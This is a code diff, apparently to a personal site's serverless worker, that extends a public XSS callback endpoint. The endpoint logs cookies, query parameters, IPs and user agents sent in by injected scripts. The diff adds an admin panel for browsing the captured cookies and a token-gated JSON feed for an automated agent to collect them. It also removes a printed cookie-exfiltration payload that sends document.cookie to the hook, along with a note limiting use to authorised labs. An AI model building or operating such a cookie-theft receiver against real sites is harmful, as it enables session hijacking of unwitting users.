@@ -148,6 +148,15 @@ function clip(s) {
   return str.length > XSS_MAX_FIELD_LEN ? `${str.slice(0, XSS_MAX_FIELD_LEN)}…` : str;
 }
 
+// 解码百分号编码；值里带裸 % 时解码会抛错，此时保持原样
+function safeDecode(s) {
+  try {
+    return decodeURIComponent(String(s ?? ""));
+  } catch {
+    return String(s ?? "");
+  }
+}
+
 // hook 统一返回 1x1 透明 GIF；加宽松 CORS 方便 fetch 跨域测试
 function gifResponse() {
   const bytes = Uint8Array.from(atob(TRANSPARENT_GIF), (c) => c.charCodeAt(0));
@@ -474,11 +483,27 @@ function adminShell(title, sub, bodyHtml, active = "visitors") {
   .hint{background:rgba(127,212,232,.06);border:1px solid rgba(127,212,232,.18);border-radius:10px;padding:12px 16px;margin-bottom:14px;color:var(--muted);font-size:13px;line-height:1.9}
   .hint b{color:var(--glow)}
   .hint code{background:rgba(0,0,0,.3);padding:2px 7px;border-radius:5px;color:var(--glow);font-family:ui-monospace,Menlo,monospace;font-size:12.5px}
-  .xss-clear{padding:14px 22px 0}
-  .xss-table{min-width:900px;table-layout:auto}
-  .xss-table th,.xss-table td{padding:12px 14px;font-size:13px;vertical-align:top}
-  .xss-table pre{margin:0;white-space:pre-wrap;word-break:break-all;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12px;line-height:1.6;color:var(--text)}
-  .col-ua{max-width:200px}.col-ref{max-width:220px}.col-data{max-width:320px}
+  .xss-count{margin-left:10px;color:var(--faint);font-size:12px}
+  .xss-toolbar{display:flex;justify-content:space-between;align-items:center;gap:12px;margin:10px 0}
+  .xss-clear-btn{padding:7px 14px;border-radius:8px;border:1px solid var(--border);background:transparent;color:var(--muted);font-size:12px;cursor:pointer}
+  .xss-clear-btn:hover{color:#ff9b8a;border-color:#ff9b8a}
+  .xss-list{display:grid;gap:10px}
+  .xss-card{border:1px solid var(--border);border-radius:12px;background:var(--surface);padding:14px 16px}
+  .xss-card-head{display:flex;justify-content:space-between;align-items:center;gap:12px;margin-bottom:8px}
+  .xss-time{font-size:12px;color:var(--faint);font-family:ui-monospace,Menlo,Consolas,monospace}
+  .xss-ip{font-size:11px;color:var(--green);background:rgba(127,247,167,.08);border:1px solid rgba(127,247,167,.2);border-radius:999px;padding:2px 9px}
+  .xss-cookie{margin:0;white-space:pre-wrap;word-break:break-all;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12.5px;line-height:1.6;color:var(--text);background:rgba(0,0,0,.22);border-radius:8px;padding:10px 12px}
+  .xss-more{margin-top:8px;color:var(--faint);font-size:12px}
+  .xss-more summary{cursor:pointer}
+  .xss-meta{margin-top:5px;word-break:break-all;color:var(--muted)}
+  .xss-meta b{color:var(--faint);margin-right:6px}
+  .xss-meta code{font-size:11.5px;color:var(--glow)}
+  .xss-empty{padding:26px;text-align:center;color:var(--faint);border:1px dashed var(--border);border-radius:12px}
+  .xss-tag{font-size:11px;color:var(--faint);border:1px solid var(--border);border-radius:999px;padding:2px 9px;margin-right:8px}
+  .xss-filter{display:flex;align-items:center;gap:14px;font-size:12px;color:var(--faint)}
+  .xss-filter a{color:var(--faint);text-decoration:none;padding:4px 10px;border:1px solid var(--border);border-radius:8px}
+  .xss-filter a.on{color:var(--glow);border-color:rgba(127,247,167,.45);background:rgba(127,247,167,.08)}
+  .xss-card.noise .xss-cookie{color:var(--faint);font-style:italic}
   .panel{border-radius:16px;background:var(--surface);border:1px solid var(--border);padding:22px;margin-top:18px}
   .back{color:var(--green);text-decoration:none;font-size:14px;padding:9px 18px;border:1px solid var(--border);border-radius:10px;display:inline-block}
   footer{margin-top:24px;color:var(--faint);font-size:12.5px}
@@ -550,46 +575,60 @@ async function ghPutBinary(env, path, bytes, sha, message) {
   return await r.json();
 }
 
-// XSS 回调记录后台页：rows 为按时间倒序的记录对象数组
-function xssPanelHtml(rows) {
-  const trs = rows
+// 判断一条记录是否真的带回了东西（请求头里有 Cookie，或参数 c 里含 =）
+function hasXssData(r) {
+  if (String(r.cookie || "").trim()) return true;
+  const raw = String((r.params || {}).c || "");
+  const c = r.dec ? raw : safeDecode(raw);
+  return c.includes("=");
+}
+
+// XSS 回调记录后台页：rows 为按时间倒序的记录对象数组；onlyData 为 true 时只显示有效记录
+function xssPanelHtml(rows, onlyData = false) {
+  const validCount = rows.filter(hasXssData).length;
+  const shown = onlyData ? rows.filter(hasXssData) : rows;
+  const cards = shown
     .map((r) => {
       const time = formatTime(r.t || 0);
-      const paramsText = Object.entries(r.params || {})
-        .map(([k, v]) => `${k}=${v}`)
+      const paramLines = Object.entries(r.params || {})
+        .map(([k, v]) => `${k}=${r.dec ? v : safeDecode(v)}`)
         .join("\n");
-      const cookieText = [r.cookie, paramsText].filter(Boolean).join("\n———\n");
-      return `<tr>
-        <td class="time">${escapeHtml(time)}</td>
-        <td>${escapeHtml(r.ip || "unknown")}</td>
-        <td class="col-ua">${escapeHtml(r.ua || "")}</td>
-        <td class="col-ref">${escapeHtml(r.referer || "")}</td>
-        <td class="col-data"><pre>${escapeHtml(cookieText || "—")}</pre></td>
-        <td class="col-data"><pre>${escapeHtml(r.url || "")}</pre></td>
-      </tr>`;
+      const blocks = [];
+      if (String(r.cookie || "").trim()) blocks.push(`Cookie 头：${r.cookie}`);
+      if (paramLines) blocks.push(paramLines);
+      const content = blocks.join("\n———\n");
+      const ok = hasXssData(r);
+      return `<article class="xss-card${ok ? "" : " noise"}">
+        <div class="xss-card-head">
+          <span class="xss-time">${ok ? "" : '<span class="xss-tag">无数据</span>'}${escapeHtml(time)}</span>
+          <span class="xss-ip">${escapeHtml(r.ip || "unknown")}</span>
+        </div>
+        <pre class="xss-cookie">${escapeHtml(content || "（无 Cookie / 参数）")}</pre>
+        <details class="xss-more">
+          <summary>UA / Referer / URL</summary>
+          <div class="xss-meta"><b>UA</b> ${escapeHtml(r.ua || "—")}</div>
+          <div class="xss-meta"><b>Referer</b> ${escapeHtml(r.referer || "—")}</div>
+          <div class="xss-meta"><b>URL</b> <code>${escapeHtml(r.url || "—")}</code></div>
+        </details>
+      </article>`;
     })
     .join("");
 
   return `
     <div class="hint">
-      <b>Hook 地址：</b><code>${HOOK_PATH}</code>
-      · 手写外带示例：<code>&lt;img src=x onerror="this.src='${HOOK_PATH}/?c='+document.cookie"&gt;</code>
-      <br>记录仅在本后台可见，可一键清空；仅用于授权靶场与自测。
+      <b>Hook：</b><code>${HOOK_PATH}</code>
+      <span class="xss-count">共 ${rows.length} 条 · 有效 ${validCount} 条</span>
     </div>
-    <div class="panel">
-      <div class="panel-title">XSS 回调记录（${rows.length}）</div>
-      <form method="POST" action="${XSS_PANEL_PATH}?op=clear" class="xss-clear">
-        <button class="btn-save" type="submit">清空全部记录</button>
-      </form>
-      <div class="table-scroll">
-        <table class="xss-table">
-          <thead><tr>
-            <th>时间</th><th>IP</th><th>UA</th><th>Referer</th><th>Cookie / 参数</th><th>完整 URL</th>
-          </tr></thead>
-          <tbody>${trs || '<tr><td colspan="6">暂无记录</td></tr>'}</tbody>
-        </table>
+    <div class="xss-toolbar">
+      <div class="xss-filter">
+        <a href="${XSS_PANEL_PATH}" class="${onlyData ? "" : "on"}">全部 ${rows.length}</a>
+        <a href="${XSS_PANEL_PATH}?only=1" class="${onlyData ? "on" : ""}">仅有数据 ${validCount}</a>
       </div>
-    </div>`;
+      <form method="POST" action="${XSS_PANEL_PATH}?op=clear">
+        <button class="xss-clear-btn" type="submit">清空记录</button>
+      </form>
+    </div>
+    <div class="xss-list">${cards || '<div class="xss-empty">暂无回调记录</div>'}</div>`;
 }
 
 function postsListHtml(msg, err) {
@@ -821,6 +860,7 @@ function adminHtml(rows, pageviews, maxUsers) {
   </header>
   <nav class="nav-tabs">
     <a href="/__panel-x7k2" class="active">访客记录</a>
+    <a href="${XSS_PANEL_PATH}">XSS 接收 ↗</a>
     <a href="/__panel-x7k2/posts">文章编辑</a>
   </nav>
   <section class="stats">
@@ -1138,9 +1178,12 @@ export default {
     // ---------- XSS 接收 hook（公开回调，不校验站点会话） ----------
     if (url.pathname.replace(/\/$/, "") === HOOK_PATH) {
       const params = {};
-      for (const [k, v] of url.searchParams) params[k] = clip(v);
+      for (const [k, v] of url.searchParams) {
+        params[k] = clip(safeDecode(v)); // 落库即解码，后台/JSON 里直接是原文
+      }
       const record = {
         t: now,
+        dec: 1, // 标记：参数已解码，后台渲染时不再二次解码
         ip,
         ua: clip(request.headers.get("User-Agent") || ""),
         referer: clip(request.headers.get("Referer") || ""),
@@ -1154,6 +1197,36 @@ export default {
         // 写入失败也不向外暴露错误，照常返回 GIF
       }
       return gifResponse();
+    }
+
+    // ---------- XSS 记录只读 JSON（供本地 Agent 拉取） ----------
+    if (url.pathname === "/__panel-x7k2/xss.json") {
+      const token = url.searchParams.get("token") || "";
+      if (!env.XSS_READ_TOKEN || token !== env.XSS_READ_TOKEN) {
+        return new Response(JSON.stringify({ error: "unauthorized" }), {
+          status: 401,
+          headers: { "Content-Type": "application/json; charset=utf-8" },
+        });
+      }
+      const listed = await env.FF_DATA.list({ prefix: XSS_KV_PREFIX });
+      const items = [];
+      for (const k of listed.keys) {
+        const raw = await env.FF_DATA.get(k.name);
+        if (!raw) continue;
+        try {
+          items.push(JSON.parse(raw));
+        } catch {
+          // skip malformed
+        }
+      }
+      items.sort((a, b) => String(b.t || "").localeCompare(String(a.t || "")));
+      return new Response(JSON.stringify({ items: items.slice(0, 100) }), {
+        headers: {
+          "Content-Type": "application/json; charset=utf-8",
+          "Access-Control-Allow-Origin": "*",
+          "Cache-Control": "no-store",
+        },
+      });
     }
 
     // ---------- XSS 记录后台（仅管理员） ----------
@@ -1192,7 +1265,8 @@ export default {
       }
       rows.sort((a, b) => (b.t || 0) - (a.t || 0));
       return new Response(
-        adminShell("XSS 记录", "FIREFLY ADMIN · XSS HOOK", xssPanelHtml(rows), "xss"),
+        adminShell("XSS 记录", "FIREFLY ADMIN · XSS HOOK",
+          xssPanelHtml(rows, url.searchParams.get("only") === "1"), "xss"),
         { headers: { "Content-Type": "text/html; charset=utf-8" } },
       );
     }
